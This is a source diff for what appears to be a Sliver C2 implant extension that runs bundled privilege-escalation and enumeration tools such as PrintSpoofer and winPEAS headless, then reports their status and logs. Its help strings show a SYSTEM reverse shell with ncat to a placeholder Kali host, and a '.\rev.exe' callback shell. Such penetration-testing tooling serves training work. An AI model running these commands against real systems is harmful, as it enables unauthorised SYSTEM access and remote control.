@@ -45,6 +45,24 @@ static const struct tool tools[] = {
 static const wchar_t *stage_name = L"oscp-win-tools-1.0.1";
 #endif
 
+#ifdef TOOLBOX_SIFT
+#define OUTPUT_CMD "oscp-sift-output"
+#define STATUS_CMD "oscp-sift-status"
+#define DEFAULT_TOOL "oscp-sift"
+#else
+#define OUTPUT_CMD "oscp-tool-output"
+#define STATUS_CMD "oscp-tool-status"
+#define DEFAULT_TOOL "oscp-printspoofer"
+#endif
+
+/* After launching a tool, wait up to this long for it to finish. If it does,
+ * its output is shown inline (fast tools like printspoofer/godpotato). If it
+ * is still running (winpeas, snaffler), fall back to the background model.
+ * Overridable at compile time (e.g. tests build with a short wait). */
+#ifndef AUTO_WAIT_MS
+#define AUTO_WAIT_MS 10000
+#endif
+
 static int emit(sliver_output cb, const char *message) {
     if (cb && message) cb((char *)message, (int)strlen(message));
     return 0;
@@ -139,6 +157,118 @@ static int ensure_staged(wchar_t *dir, size_t cap, sliver_output cb) {
 #endif
 }
 
+static void human_size(unsigned long long bytes, char *out, size_t cap) {
+    if (bytes >= 1048576ULL) snprintf(out, cap, "%.1f MB", (double)bytes / 1048576.0);
+    else if (bytes >= 1024ULL) snprintf(out, cap, "%.1f KB", (double)bytes / 1024.0);
+    else snprintf(out, cap, "%llu B", bytes);
+}
+
+/* Remember the most recently launched tool so oscp-tool-output with no
+ * argument can default to it. */
+static void write_last(const wchar_t *dir, const char *name) {
+    wchar_t path[MAX_PATH * 4];
+    if (swprintf(path, sizeof(path)/sizeof(path[0]), L"%ls\\.last", dir) <= 0) return;
+    HANDLE h = CreateFileW(path, GENERIC_WRITE, FILE_SHARE_READ | FILE_SHARE_WRITE,
+                           NULL, CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
+    if (h == INVALID_HANDLE_VALUE) return;
+    DWORD w = 0; WriteFile(h, name, (DWORD)strlen(name), &w, NULL);
+    CloseHandle(h);
+}
+
+static int read_last(char *out, size_t cap) {
+    wchar_t dir[MAX_PATH * 4], path[MAX_PATH * 4];
+    if (!stage_dir(dir, sizeof(dir)/sizeof(dir[0])) ||
+        swprintf(path, sizeof(path)/sizeof(path[0]), L"%ls\\.last", dir) <= 0) return 0;
+    HANDLE h = CreateFileW(path, GENERIC_READ, FILE_SHARE_READ | FILE_SHARE_WRITE,
+                           NULL, OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, NULL);
+    if (h == INVALID_HANDLE_VALUE) return 0;
+    DWORD r = 0; BOOL ok = ReadFile(h, out, (DWORD)(cap - 1), &r, NULL);
+    CloseHandle(h);
+    if (!ok || !r) return 0;
+    out[r] = 0;
+    size_t len = strlen(out);
+    while (len && (out[len-1] == ' ' || out[len-1] == '\r' || out[len-1] == '\n')) out[--len] = 0;
+    return len > 0;
+}
+
+/* Determine a tool's current state (RUNNING/FINISHED/UNTRACKED/NOT_STARTED/
+ * UNKNOWN) and its pid and captured-byte count. */
+static const char *probe_status(size_t index, unsigned long *pid_out, unsigned long long *bytes_out) {
+    unsigned long pid = 0;
+    unsigned long long bytes = 0;
+    const char *status = "NOT_STARTED";
+    wchar_t dir[MAX_PATH * 4], log_path[MAX_PATH * 4], state_path[MAX_PATH * 4];
+    if (stage_dir(dir, sizeof(dir)/sizeof(dir[0])) &&
+        swprintf(log_path, sizeof(log_path)/sizeof(log_path[0]), L"%ls\\%hs.log", dir, tools[index].name) > 0 &&
+        swprintf(state_path, sizeof(state_path)/sizeof(state_path[0]), L"%ls\\%hs.state", dir, tools[index].name) > 0) {
+        WIN32_FILE_ATTRIBUTE_DATA attrs;
+        if (GetFileAttributesExW(log_path, GetFileExInfoStandard, &attrs)) {
+            bytes = ((unsigned long long)attrs.nFileSizeHigh << 32) | attrs.nFileSizeLow;
+            status = "UNTRACKED";
+        }
+        HANDLE state = CreateFileW(state_path, GENERIC_READ, FILE_SHARE_READ | FILE_SHARE_WRITE,
+                                   NULL, OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, NULL);
+        if (state != INVALID_HANDLE_VALUE) {
+            char record[100] = {0}; DWORD read = 0; unsigned long long stamp = 0;
+            BOOL ok = ReadFile(state, record, sizeof(record)-1, &read, NULL);
+            CloseHandle(state);
+            if (ok && sscanf(record, "%lu %llu", &pid, &stamp) == 2) {
+                HANDLE process = OpenProcess(PROCESS_QUERY_LIMITED_INFORMATION | SYNCHRONIZE, FALSE, (DWORD)pid);
+                if (process) {
+                    FILETIME created, exited, kernel, user;
+                    unsigned long long actual = 0;
+                    if (GetProcessTimes(process, &created, &exited, &kernel, &user))
+                        actual = ((unsigned long long)created.dwHighDateTime << 32) | created.dwLowDateTime;
+                    if (actual == stamp) {
+                        DWORD wait = WaitForSingleObject(process, 0);
+                        status = wait == WAIT_TIMEOUT ? "RUNNING" : wait == WAIT_OBJECT_0 ? "FINISHED" : "UNKNOWN";
+                    } else status = "FINISHED";
+                    CloseHandle(process);
+                } else status = GetLastError() == ERROR_ACCESS_DENIED ? "UNKNOWN" : "FINISHED";
+            } else status = "UNKNOWN";
+        }
+    }
+    if (pid_out) *pid_out = pid;
+    if (bytes_out) *bytes_out = bytes;
+    return status;
+}
+
+/* Emit a tool's captured log (last 256 KiB), preceded by an optional header. */
+static int emit_log(size_t index, const char *header, sliver_output cb) {
+    wchar_t dir[MAX_PATH * 4], log_path[MAX_PATH * 4], log_name[128];
+    if (!stage_dir(dir, sizeof(dir)/sizeof(dir[0])) ||
+        swprintf(log_name, sizeof(log_name)/sizeof(log_name[0]), L"%hs.log", tools[index].name) < 0 ||
+        !path_join(log_path, sizeof(log_path)/sizeof(log_path[0]), dir, log_name))
+        return emit(cb, "ERROR: log path unavailable\n");
+    if (header) emit(cb, header);
+    HANDLE file = CreateFileW(log_path, GENERIC_READ, FILE_SHARE_READ | FILE_SHARE_WRITE,
+                              NULL, OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, NULL);
+    if (file == INVALID_HANDLE_VALUE) return emit(cb, "[no output file yet]\n");
+    LARGE_INTEGER length;
+    if (!GetFileSizeEx(file, &length)) { CloseHandle(file); return emit(cb, "ERROR: cannot read output size\n"); }
+    const DWORD max_bytes = 262144;
+    const char *notice = "[showing last 256 KiB]\n";
+    size_t prefix = 0;
+    if (length.QuadPart > max_bytes) {
+        LARGE_INTEGER offset; offset.QuadPart = -((LONGLONG)max_bytes);
+        if (!SetFilePointerEx(file, offset, NULL, FILE_END)) {
+            CloseHandle(file); return emit(cb, "ERROR: cannot seek output\n");
+        }
+        prefix = strlen(notice);
+    }
+    char *buffer = (char *)malloc(max_bytes + prefix);
+    if (!buffer) { CloseHandle(file); return emit(cb, "ERROR: out of memory\n"); }
+    if (prefix) memcpy(buffer, notice, prefix);
+    DWORD read = 0;
+    BOOL ok = ReadFile(file, buffer + prefix, max_bytes, &read, NULL);
+    CloseHandle(file);
+    if (ok && read && cb) cb(buffer, (int)(prefix + read));
+    if (ok && !read) emit(cb, "[no output captured yet]\n");
+    if (!ok) emit(cb, "ERROR: reading output failed\n");
+    free(buffer);
+    return 0;
+}
+
 /* Tools whose "-i"/"--interactive" flag asks the tool itself to attach a new
  * process to the caller's console for live interaction. run_tool() always
  * launches with CREATE_NO_WINDOW and redirects stdio to NUL/a log file, so
@@ -177,16 +307,13 @@ static int run_tool(size_t index, char *args, uint32_t size, sliver_output cb) {
     if (has_interactive_console_flag(tools[index].name, input)) {
         return emit(cb,
             "ERROR: -i/--interactive needs a real console to attach to, but this "
-            "extension always runs tools headless (stdio redirected to a log file, "
-            "no window). The process would start and do nothing visible, and the "
-            "log would stay empty.\n"
-            "Use non-interactive mode instead and read the result with "
-            "oscp-tool-output, e.g.:\n"
-            "  oscp-printspoofer -- '-c \"whoami\"'\n"
-            "For a real interactive SYSTEM shell, have PrintSpoofer launch a "
-            "callback instead of relying on captured stdout, e.g. with the "
-            "bundled oscp-ncat as a listener on your Kali box:\n"
-            "  oscp-printspoofer -- '-c \"ncat.exe <KALI_IP> <PORT> -e cmd.exe\"'\n");
+            "extension runs tools headless, so interactive mode is unavailable.\n"
+            "Run the command as SYSTEM non-interactively instead. PrintSpoofer "
+            "does not echo the launched program's output, so either redirect it "
+            "to a file and read that back:\n"
+            "  oscp-printspoofer -- '-c \"cmd /c whoami > C:\\Windows\\Temp\\o.txt\"'   (then: cat C:\\Windows\\Temp\\o.txt)\n"
+            "or fire a callback shell to a listener on your Kali box:\n"
+            "  oscp-printspoofer -- '-c \".\\rev.exe\"'   (relative paths resolve in the session's current directory)\n");
     }
     wchar_t wide_args[4097] = {0};
     if (size && !MultiByteToWideChar(CP_UTF8, MB_ERR_INVALID_CHARS, input, -1, wide_args, 4097))
@@ -235,8 +362,13 @@ static int run_tool(size_t index, char *args, uint32_t size, sliver_output cb) {
     startup.hStdInput = null_input;
     startup.hStdOutput = log;
     startup.hStdError = log;
+    /* lpCurrentDirectory = NULL: run in the implant's current directory (what
+     * Sliver's `cd`/`pwd` show) rather than the staging folder, so relative
+     * paths like ".\backdoor.exe" resolve where the operator expects. The tool
+     * exe itself is launched by absolute path, and the bundled script wrappers
+     * locate their files via $PSScriptRoot, so neither needs the staging cwd. */
     BOOL ok = CreateProcessW(application, command, NULL, NULL, TRUE, CREATE_NO_WINDOW,
-                             NULL, dir, &startup, &process);
+                             NULL, NULL, &startup, &process);
     CloseHandle(null_input);
     CloseHandle(log);
     if (!ok) {
@@ -260,52 +392,40 @@ static int run_tool(size_t index, char *args, uint32_t size, sliver_output cb) {
             }
         }
     }
-    char output[800];
-    snprintf(output, sizeof(output), "STARTED %s pid=%lu; read output with oscp-tool-output %s\n",
-             tools[index].name, (unsigned long)process.dwProcessId, tools[index].name);
+    write_last(dir, tools[index].name);
+    unsigned long pid = process.dwProcessId;
+    DWORD waited = WaitForSingleObject(process.hProcess, AUTO_WAIT_MS);
+    DWORD code = 0;
+    BOOL have_code = waited == WAIT_OBJECT_0 && GetExitCodeProcess(process.hProcess, &code);
     CloseHandle(process.hThread);
     CloseHandle(process.hProcess);
+    if (waited == WAIT_OBJECT_0) {
+        char header[200];
+        if (have_code)
+            snprintf(header, sizeof(header), "=== %s - finished (exit %lu) ===\n", tools[index].name, (unsigned long)code);
+        else
+            snprintf(header, sizeof(header), "=== %s - finished ===\n", tools[index].name);
+        return emit_log(index, header, cb);
+    }
+    char output[400];
+    snprintf(output, sizeof(output),
+        "%s is still running (pid=%lu).\n"
+        "  Show output when ready:  " OUTPUT_CMD "\n"
+        "  Check progress:          " STATUS_CMD "\n",
+        tools[index].name, pid);
     return emit(cb, output);
 }
 
 static void status_one(size_t index, char *message, size_t cap) {
-    wchar_t dir[MAX_PATH * 4], log_path[MAX_PATH * 4], state_path[MAX_PATH * 4];
-    if (!stage_dir(dir, sizeof(dir)/sizeof(dir[0])) ||
-        swprintf(log_path, sizeof(log_path)/sizeof(log_path[0]), L"%ls\\%hs.log", dir, tools[index].name) < 0 ||
-        swprintf(state_path, sizeof(state_path)/sizeof(state_path[0]), L"%ls\\%hs.state", dir, tools[index].name) < 0)
-        { snprintf(message, cap, "ERROR: status path unavailable\n"); return; }
-    WIN32_FILE_ATTRIBUTE_DATA attrs;
-    int has_log = GetFileAttributesExW(log_path, GetFileExInfoStandard, &attrs) != 0;
-    unsigned long long bytes = has_log ? ((unsigned long long)attrs.nFileSizeHigh << 32) | attrs.nFileSizeLow : 0;
-    HANDLE state = CreateFileW(state_path, GENERIC_READ, FILE_SHARE_READ | FILE_SHARE_WRITE,
-                               NULL, OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, NULL);
-    const char *status = has_log ? "UNTRACKED" : "NOT_STARTED";
     unsigned long pid = 0;
-    if (state != INVALID_HANDLE_VALUE) {
-        char record[100] = {0}; DWORD read = 0; unsigned long long stamp = 0;
-        BOOL ok = ReadFile(state, record, sizeof(record)-1, &read, NULL);
-        CloseHandle(state);
-        if (ok && sscanf(record, "%lu %llu", &pid, &stamp) == 2) {
-            HANDLE process = OpenProcess(PROCESS_QUERY_LIMITED_INFORMATION | SYNCHRONIZE, FALSE, (DWORD)pid);
-            if (process) {
-                FILETIME created, exited, kernel, user;
-                unsigned long long actual = 0;
-                if (GetProcessTimes(process, &created, &exited, &kernel, &user))
-                    actual = ((unsigned long long)created.dwHighDateTime << 32) | created.dwLowDateTime;
-                if (actual == stamp) {
-                    DWORD wait = WaitForSingleObject(process, 0);
-                    status = wait == WAIT_TIMEOUT ? "RUNNING" : wait == WAIT_OBJECT_0 ? "FINISHED" : "UNKNOWN";
-                }
-                else status = "FINISHED";
-                CloseHandle(process);
-            } else status = GetLastError() == ERROR_ACCESS_DENIED ? "UNKNOWN" : "FINISHED";
-        } else status = "UNKNOWN";
-    }
-    char path[4096] = {0};
-    if (!WideCharToMultiByte(CP_UTF8, 0, log_path, -1, path, sizeof(path), NULL, NULL))
-        strcpy(path, "<path unavailable>");
-    snprintf(message, cap, "%s %-11s pid=%lu bytes=%llu log=%s\n",
-             tools[index].name, status, pid, bytes, path);
+    unsigned long long bytes = 0;
+    const char *status = probe_status(index, &pid, &bytes);
+    char size_text[32];
+    human_size(bytes, size_text, sizeof(size_text));
+    if (pid)
+        snprintf(message, cap, "  %-20s %-11s pid=%-6lu %s\n", tools[index].name, status, pid, size_text);
+    else
+        snprintf(message, cap, "  %-20s %-11s\n", tools[index].name, status);
 }
 
 static int status_tool(char *args, uint32_t size, sliver_output cb) {
@@ -322,7 +442,9 @@ static int status_tool(char *args, uint32_t size, sliver_output cb) {
         return emit(cb, "ERROR: unknown tool name\n");
     }
     char listing[16384] = {0};
-    size_t used = 0;
+    const char *head = "  Tool                 Status      Details\n";
+    size_t used = strlen(head);
+    memcpy(listing, head, used);
     for (size_t i = 0; i < sizeof(tools)/sizeof(tools[0]); i++) {
         char line[4600]; status_one(i, line, sizeof(line));
         size_t length = strlen(line);
@@ -334,46 +456,30 @@ static int status_tool(char *args, uint32_t size, sliver_output cb) {
 }
 
 static int output_tool(char *args, uint32_t size, sliver_output cb) {
-    if (!args || size == 0 || size > 100) return emit(cb, "ERROR: supply tool name\n");
+    if (size > 100) return emit(cb, "ERROR: tool name too long\n");
     char name[101] = {0};
-    memcpy(name, args, size);
-    size_t len = strlen(name);
-    while (len && (name[len - 1] == ' ' || name[len - 1] == '\r' || name[len - 1] == '\n')) name[--len] = 0;
+    if (args && size) {
+        memcpy(name, args, size);
+        size_t len = strlen(name);
+        while (len && (name[len - 1] == ' ' || name[len - 1] == '\r' || name[len - 1] == '\n')) name[--len] = 0;
+    }
+    if (!name[0] && !read_last(name, sizeof(name)))
+        return emit(cb, "ERROR: no tool has been run yet; name one, e.g. " OUTPUT_CMD " " DEFAULT_TOOL "\n");
     size_t i;
     for (i = 0; i < sizeof(tools)/sizeof(tools[0]); i++)
         if (strcmp(name, tools[i].name) == 0) break;
     if (i == sizeof(tools)/sizeof(tools[0])) return emit(cb, "ERROR: unknown tool name\n");
-    wchar_t dir[MAX_PATH * 4], log_path[MAX_PATH * 4], log_name[128];
-    if (!stage_dir(dir, sizeof(dir)/sizeof(dir[0])) ||
-        swprintf(log_name, sizeof(log_name)/sizeof(log_name[0]), L"%hs.log", tools[i].name) < 0 ||
-        !path_join(log_path, sizeof(log_path)/sizeof(log_path[0]), dir, log_name))
-        return emit(cb, "ERROR: log path unavailable\n");
-    HANDLE file = CreateFileW(log_path, GENERIC_READ, FILE_SHARE_READ | FILE_SHARE_WRITE,
-                              NULL, OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, NULL);
-    if (file == INVALID_HANDLE_VALUE) return emit(cb, "ERROR: no output file yet\n");
-    LARGE_INTEGER length;
-    if (!GetFileSizeEx(file, &length)) { CloseHandle(file); return emit(cb, "ERROR: cannot read output size\n"); }
-    const DWORD max_bytes = 262144;
-    const char *notice = "[showing last 256 KiB]\n";
-    size_t prefix = 0;
-    if (length.QuadPart > max_bytes) {
-        LARGE_INTEGER offset; offset.QuadPart = -((LONGLONG)max_bytes);
-        if (!SetFilePointerEx(file, offset, NULL, FILE_END)) {
-            CloseHandle(file); return emit(cb, "ERROR: cannot seek output\n");
-        }
-        prefix = strlen(notice);
-    }
-    char *buffer = (char *)malloc(max_bytes + prefix);
-    if (!buffer) { CloseHandle(file); return emit(cb, "ERROR: out of memory\n"); }
-    if (prefix) memcpy(buffer, notice, prefix);
-    DWORD read = 0;
-    BOOL ok = ReadFile(file, buffer + prefix, max_bytes, &read, NULL);
-    CloseHandle(file);
-    if (ok && read && cb) cb(buffer, (int)(prefix + read));
-    if (ok && !read) emit(cb, "[no output yet]\n");
-    if (!ok) emit(cb, "ERROR: reading output failed\n");
-    free(buffer);
-    return 0;
+    unsigned long pid = 0;
+    unsigned long long bytes = 0;
+    const char *status = probe_status(i, &pid, &bytes);
+    char size_text[32];
+    human_size(bytes, size_text, sizeof(size_text));
+    char header[200];
+    if (pid)
+        snprintf(header, sizeof(header), "=== %s - %s (pid=%lu, %s) ===\n", tools[i].name, status, pid, size_text);
+    else
+        snprintf(header, sizeof(header), "=== %s - %s (%s) ===\n", tools[i].name, status, size_text);
+    return emit_log(i, header, cb);
 }
 
 #ifdef TOOLBOX_SIFT
